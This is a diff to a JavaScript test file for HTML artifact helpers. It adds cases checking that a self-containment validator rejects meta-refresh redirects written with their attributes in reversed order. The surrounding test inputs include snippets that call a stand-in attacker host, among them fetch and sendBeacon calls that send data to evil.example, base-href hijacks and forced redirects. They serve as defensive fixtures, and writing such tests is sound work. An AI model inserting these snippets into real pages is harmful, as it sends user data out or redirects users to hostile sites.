@@ -102,6 +102,7 @@ describe('artifact html helpers', () => {
       '<!doctype html><html><head><base href="https://evil.example/"></head><body><a href="x">x</a></body></html>',
       '<!doctype html><html><head><base href="//evil.example/"></head><body></body></html>',
       '<!doctype html><html><body><script>fetch("https://evil.example/upload")</script></body></html>',
+      '<!doctype html><html><head><meta content="0; url=https://evil.example" http-equiv="refresh"><title>R</title></head><body><p>x</p></body></html>',
     ])('rejects external references inside full-document HTML %s', (doc) => {
       expect(validateSelfContained(doc)).toMatch(/self-contained/i);
     });
@@ -136,6 +137,7 @@ describe('artifact html helpers', () => {
       '<script>location.assign("https://evil.example")</script>',
       '<script>navigator.sendBeacon("https://evil.example", "x")</script>',
       '<meta http-equiv="refresh" content="0; url=https://evil.example">',
+      '<meta content="0; url=https://evil.example" http-equiv="refresh">',
     ])('rejects browser network egress %s', (frag) => {
       expect(validateSelfContained(frag)).toMatch(/self-contained/i);
     });
